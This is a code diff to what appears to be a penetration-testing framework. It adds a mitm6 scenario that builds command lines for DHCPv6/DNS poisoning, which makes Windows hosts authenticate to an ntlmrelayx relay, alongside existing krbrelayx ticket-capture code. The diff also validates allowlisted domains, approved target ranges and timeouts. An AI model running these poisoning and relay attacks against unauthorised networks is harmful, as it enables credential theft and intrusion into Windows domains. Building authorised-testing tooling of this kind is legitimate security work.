@@ -86,6 +86,10 @@ class Scenario(str, Enum):
     # account trusted for unconstrained delegation, decrypt every incoming AP-REQ that carries a
     # delegated TGT and save it (ccache). A persistent listener like the rest; coercions feed it.
     krbrelayx = "krbrelayx"
+    # mitm6: DHCPv6 / Router Advertisement poisoning plus the DNS answers that make Windows hosts
+    # authenticate to a relay listener run beside it (-d domains is an allowlist). Not a relay of
+    # its own: it is the poisoner that FEEDS the relay stack.
+    mitm6 = "mitm6"
     # NOTE (SCCM, per subat0mik/Misconfiguration-Manager): the two scenarios above are ntlmrelayx's
     # only SCCM-NAMED relay modules (sccmpoliciesattack, sccmdpattack). The repo's other relay-based
     # SCCM techniques are generic relays to a site system and are driven with the scenarios already
@@ -184,6 +188,9 @@ class RelayStartSpec(BaseModel):
     pivot_id: str = ""
     pivot_listen_addr: str = ""
     pivot_listen_port: int = 445
+    # mitm6: explicit DNS domains it may answer (allowlist, no wildcard) and the bounded life;
+    # `targets` are the victim ranges the poisoning is approved for.
+    mitm6_domains: list[str] = Field(default_factory=list)
     # krbrelayx (unconstrained-delegation TGT capture): the account trusted for delegation whose
     # Kerberos keys we hold, the salt for a password login (case-sensitive), and how long the
     # listener may stay up before the runner stops it. relay_target is the DC's address (-dc-ip).
@@ -255,6 +262,28 @@ class RelayStartSpec(BaseModel):
             raise ValueError("salt: the account's Kerberos salt, no control characters")
         return value
 
+    @field_validator("mitm6_domains")
+    @classmethod
+    def _mitm6_domains(cls, value: list[str]) -> list[str]:
+        if len(value) > 8:
+            raise ValueError("mitm6_domains: at most eight domains")
+        out: list[str] = []
+        for domain in value:
+            domain = str(domain).strip().rstrip(".").lower()
+            try:
+                ipaddress.ip_address(domain)
+                is_address = True
+            except ValueError:
+                is_address = False
+            if is_address:
+                raise ValueError("mitm6_domains: explicit fully qualified domains, not addresses")
+            if not domain or "*" in domain or not _FQDN.match(domain) or "." not in domain:
+                raise ValueError("mitm6_domains: explicit fully qualified domains (no wildcard), e.g. corp.example")
+            if domain in out:
+                raise ValueError("each mitm6 domain once")
+            out.append(domain)
+        return out
+
     @field_validator("pivot_id")
     @classmethod
     def _pivot_id(cls, value: str) -> str:
@@ -319,8 +348,26 @@ class RelayStartSpec(BaseModel):
             return self
         if self.account is not None or self.salt is not None:
             raise ValueError("account and salt are options of scenario krbrelayx")
+        if s is Scenario.mitm6:
+            # poisoning, not relaying: it answers DHCPv6/DNS on the segment of `targets` for the
+            # domains given, and every other scenario option is a mistake. The interface comes from
+            # the egress lock; relay_target, when given, is the host it impersonates for Kerberos.
+            if not self.targets:
+                raise ValueError("mitm6 needs targets: the victim addresses/ranges the poisoning is approved for")
+            if not self.mitm6_domains:
+                raise ValueError("mitm6 needs mitm6_domains: explicit domains it may answer (no wildcard)")
+            if self.names or self.wpad:
+                raise ValueError("names and wpad are options of responder_poison only")
+            for name in ("template", "escalate_user", "add_computer", "shadow_target", "command", "query",
+                         "account", "salt", "pivot_id", "pivot_listen_addr", "pivot_listen_port"):
+                value = getattr(self, name)
+                if value not in (None, "", 0, 445):
+                    raise ValueError(f"{name} is not an option for scenario mitm6")
+            return self
+        if self.mitm6_domains:
+            raise ValueError("mitm6_domains is an option of scenario mitm6")
         if self.timeout_s != 600:
-            raise ValueError("timeout_s is an option of scenario krbrelayx")
+            raise ValueError("timeout_s is an option of scenario krbrelayx or mitm6")
         if self.pivot_id or self.pivot_listen_addr or self.pivot_listen_port != 445:
             if not self.pivot_id or not self.pivot_listen_addr:
                 raise ValueError("a relay behind a Perch needs pivot_id and pivot_listen_addr (the jump-host "
@@ -372,8 +419,8 @@ class RelayStartSpec(BaseModel):
 
     def target_uri(self) -> str:
         """The -t value: scheme (from scenario) + host + any fixed path the scenario requires."""
-        if self.scenario is Scenario.krbrelayx:
-            raise ValueError("krbrelayx captures tickets; it has no relay target URI")
+        if self.scenario in (Scenario.krbrelayx, Scenario.mitm6):
+            raise ValueError("this scenario has no relay target URI (krbrelayx captures; mitm6 poisons)")
         scheme = _SCHEME[self.scenario]
         path = _FIXED_URI_PATH.get(self.scenario.value, "")
         return f"{scheme}://{self.relay_target}{path}"
@@ -383,8 +430,8 @@ def build_relay_argv(spec: RelayStartSpec, *, output_base: str) -> list[str]:
     """The ntlmrelayx argument vector for a scenario's listener. No secret here (a relay uses the
     victim's auth), so nothing is masked. output_base is a runner-written loot path. The runner
     execs this list (no shell) and keeps the process alive; coercion is a separate call."""
-    if spec.scenario is Scenario.krbrelayx:
-        raise ValueError("krbrelayx is started with build_krbrelayx_argv (it holds the delegating account's key)")
+    if spec.scenario in (Scenario.krbrelayx, Scenario.mitm6):
+        raise ValueError("krbrelayx and mitm6 are started with their own builders")
     uri = spec.target_uri()
     argv: list[str] = ["ntlmrelayx.py", "-t", uri, "-smb2support", "-of", output_base]
 
@@ -552,6 +599,39 @@ def parse_krbrelayx(stdout: str) -> dict:
     error = next((match.group("msg") for match in (_KRB_ERR.match(line.strip()) for line in stdout.splitlines())
                   if match), None)
     return {"tickets": tickets, "saved": saved, "error": error}
+
+
+# ---- mitm6: DHCPv6 / RA poisoning that feeds the relay stack ---------------------------------
+
+def build_mitm6_argv(spec: RelayStartSpec, *, interface: str) -> list[str]:
+    """The mitm6 argument vector: the interface from the egress lock, the attacker address on it,
+    one -d allowlist per domain (no wildcard), the first domain as the DNS search domain, and -v
+    so the runner's drain sees what it answered. `timeout` bounds the session; relay_stop kills it
+    sooner. It relays nothing itself: a relay listener beside it (ntlmrelayx -6 -wh ...) receives
+    the authentications the poisoned hosts send."""
+    if spec.scenario is not Scenario.mitm6:
+        raise ValueError("build_mitm6_argv is for scenario mitm6")
+    if not spec.mitm6_domains:
+        raise ValueError("mitm6 needs at least one domain")
+    argv = ["timeout", str(spec.timeout_s), "mitm6", "-i", interface, "-v"]
+    argv += ["-4" if len(spec.listener_ip.split(".")) == 4 else "-6", spec.listener_ip]
+    for domain in spec.mitm6_domains:
+        argv += ["-d", domain]
+    argv += ["-l", spec.mitm6_domains[0]]
+    if spec.relay_target:
+        argv += ["-r", spec.relay_target]
+    exempt = {interface, spec.listener_ip, spec.relay_target, *spec.mitm6_domains}
+    exempt.discard("")  # type: ignore[arg-type]
+    for arg in argv:
+        if arg in exempt:
+            continue
+        if not _SAFE_ARG.match(arg):
+            raise ValueError(f"refusing unsafe argument: {arg!r}")
+    return argv
+
+
+def render_mitm6_command(spec: RelayStartSpec, *, interface: str = "<egress-iface>") -> str:
+    return " ".join(build_mitm6_argv(spec, interface=interface))
 
 
 def ticket_name_parts(name: str) -> tuple[str, str]:
